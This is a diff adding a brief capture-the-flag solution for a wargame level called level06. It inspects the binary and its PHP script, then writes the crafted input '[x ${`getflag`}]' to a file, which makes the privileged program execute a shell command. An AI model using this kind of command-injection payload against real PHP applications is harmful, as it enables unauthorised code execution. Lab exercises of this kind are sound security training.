@@ -1,0 +1,7 @@
+nm -u level06
+
+cat level06.php
+
+echo '[x ${`getflag`}]' > /tmp/getflag
+
+./level06 /tmp/getflag
